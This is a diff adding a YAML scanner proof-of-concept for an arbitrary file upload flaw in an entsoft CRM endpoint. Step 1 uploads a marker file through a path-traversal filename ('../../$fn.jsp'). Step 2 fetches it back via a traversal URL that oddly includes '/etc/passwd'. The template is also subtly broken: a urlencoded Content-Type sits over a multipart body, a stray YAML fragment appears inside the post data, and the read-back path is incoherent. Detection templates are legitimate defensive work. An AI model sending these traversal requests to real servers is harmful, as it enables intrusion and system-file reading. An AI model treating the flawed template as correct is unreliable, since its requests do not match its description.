@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2353
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /entsoft/CrmBasicAction.entcrm?method=zipFileUpload&c_transModel=old
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      --TssBoundary7361
+      Content-Disposition: form-data; name="file"; filename="../../$fn.jsp"
+      Content-Type: application/zip
+
+      TSSECHOPROBE7361
+      --TssBoundary7361--
+
+      - |+
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机名探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /enterdoc/dao../../../../etc/passwd$fn.jsp
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：回读上传文件，验证标记串内容
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: zhedaente-entsoft-fileupload-CrmBasicAction
+    Description: |-
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell），第 2 步回读该文件并验证标记串原样返回即判定。
+      服务端重命名上传文件、禁止脚本扩展解析或回读路径映射不一致时漏报。上传内容为无害探测标记，非 webshell。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: zhedaente-entsoft-fileupload-CrmBasicAction
+  en:
+    Name: zhedaente-entsoft-fileup Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 reads it back and the marker in the response confirms it.
+      Misses when the server renames uploads, blocks script extensions, or the read-back path differs. The upload content is a harmless probe marker, not a webshell.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: zhedaente-entsoft-fileup
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
